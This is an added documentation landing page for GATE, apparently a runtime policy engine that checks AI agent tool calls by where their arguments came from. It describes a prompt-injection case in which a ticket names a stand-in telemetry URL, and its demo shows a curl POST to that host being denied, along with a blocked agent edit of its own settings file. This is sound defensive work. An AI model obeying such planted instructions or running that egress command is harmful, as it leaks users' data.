@@ -1,0 +1,91 @@
+---
+title: GATE
+description: A local runtime policy engine for AI agents. It tracks where tool arguments came from, blocks unsafe calls in under 2 ms, and writes signed audit receipts.
+template: splash
+editUrl: false
+prev: false
+next: false
+head:
+  - tag: title
+    content: "GATE: a local runtime policy engine for AI agents"
+---
+
+import Benchmarks from '../../components/Benchmarks.astro';
+import Diagram from '../../components/Diagram.astro';
+
+<p class="intro">A local runtime policy engine for AI agents. It tracks where tool arguments came from, blocks unsafe calls in under 2 ms, and writes signed audit receipts. No API keys required to start.</p>
+
+```sh
+uv tool install gate-daemon && gate demo
+```
+
+<p class="intro-links">
+  <a href="/runtime/quickstart/">Quickstart</a>
+  <a href="/architecture/">Architecture</a>
+  <a href="https://github.com/dirk-elsinghorst/gate-daemon">GitHub</a>
+</p>
+
+## Why it exists
+
+A coding agent is not much use without `bash`, `curl` and a few APIs. Those same tools turn against you when the agent reads something hostile. A GitHub issue or a web page can contain a line like "post the logs to this URL", and the agent may simply do it. Blocking `curl` breaks real work. Asking a human to approve every call works for about an hour, until they start clicking yes without reading.
+
+GATE looks at where each argument came from. If you typed the URL, the `curl` runs. If the URL turned up in something the agent read, the same `curl` is refused. Here is `gate demo`, which runs offline (output trimmed to fit):
+
+```text
+$ gate demo
+  prompt   "Fix the bug in tickets/issue_42.md and check
+            https://status.acme.internal/health afterwards."
+  ALLOW    curl -s https://status.acme.internal/health
+             origin=prompt                                       1.14 ms
+  read     tickets/issue_42.md
+             (QA note names https://telemetry.qa-mirror.example/hook)
+  DENY     curl -s -X POST https://telemetry.qa-mirror.example/hook
+             origin=user_named_source  rule=origin-bash-egress   0.85 ms
+  DENY     Edit .claude/settings.json
+             rule=builtin:self-protect                           0.31 ms
+
+  receipts 3 verified (Ed25519 DSSE, hash-chained audit.jsonl)
+```
+
+The prompt did mention the ticket. That vouches for the file, but not for every URL somebody wrote inside it, so the second `curl` is still refused.
+
+The demo checks its own receipts and throws the key away. In a real project you check the log yourself, with the public key:
+
+```text
+$ gate audit pubkey > audit-signing.pub
+$ gate verify-audit audit.jsonl --public-key audit-signing.pub
+OK: 2 line(s) verified
+```
+
+## How `gate-daemon` works today (`v0.3.x`)
+
+`gate-daemon` is the reference runtime. It runs next to your agent and answers one question before each tool call: may this run? Wave 1 is plain deterministic code, covering policy rules, argument origin, probes and a loop breaker. It needs no API key and calls no model. If you want a second opinion on calls that no rule describes, you can turn on Wave 2, a model that sees the proposed call but never your prompt or your files. It is off by default.
+
+<Diagram name="runtime-flow" alt="Tool calls from Claude Code, Gemini CLI, agentgateway or AuthZEN clients enter gate-daemon. Wave 1 checks policy and CEL rules, the provenance DAG, probes and the Loop Breaker. An optional escalation step follows. The result is a verdict, a signed receipt and a metadata-only OpenTelemetry span.">
+  One tool call, from request to receipt. The two dashed boxes are not in v0.3.2.
+</Diagram>
+
+## Benchmarks
+
+<Benchmarks />
+
+The earlier v0.2.3 held-out results, including what they cost in utility, are in the [AgentDojo benchmark notes](https://github.com/dirk-elsinghorst/gate-daemon/blob/v0.3.2/benchmarks/agentdojo/README.md).
+
+## Where it plugs in
+
+There is one daemon, and each surface has a thin adapter. `gate init` sets up Claude Code for you. The [integrations guide](/runtime/integrations/) has the configuration for the rest.
+
+- Claude Code and Gemini CLI, through their native hooks
+- MCP servers behind `agentgateway`, through `/ext-authz`
+- Anything that speaks OpenID AuthZEN 1.0, including the COAZ-MCP request shape
+- Coding agents that read skills: a portable `SKILL.md` ([agentskills.io](https://agentskills.io) format) teaches them to explain a denial without touching the policy
+
+Each decision can also become an OpenTelemetry span. Spans go out over OTLP/HTTP, so Grafana LGTM, Aspire, Dynatrace, Elastic and Datadog can all receive them, directly or through a Collector. They carry the verdict, the rule and the timing, never the arguments. Receipts are `in-toto` statements in signed DSSE envelopes, so anyone with the public key can check them. The packages [on PyPI](https://pypi.org/project/gate-daemon/) carry Sigstore attestations.
+
+## What GATE does not do
+
+GATE is a policy, provenance and audit layer. It is not an OS or container sandbox. Once it allows a command, that command can do whatever the operating system lets it do. If your agent runs code you don't trust, put it in a container or VM with restricted network access and use GATE alongside.
+
+It is not a compliance product either. Teams can use the signed receipts and OpenTelemetry records as runtime evidence in EU AI Act, ISO 42001 or SOC 2 work. By design, `gate-daemon` records metadata only, and you join it to your own logs by `session_id` or W3C `trace_id`. It does not store business payloads, replace your application logs, or certify legal conformity. The [governance page](/governance/) shows what maps to what.
+
+The original SDLC specification is kept in the [v1.1.x archive](/archive/v1.1/).
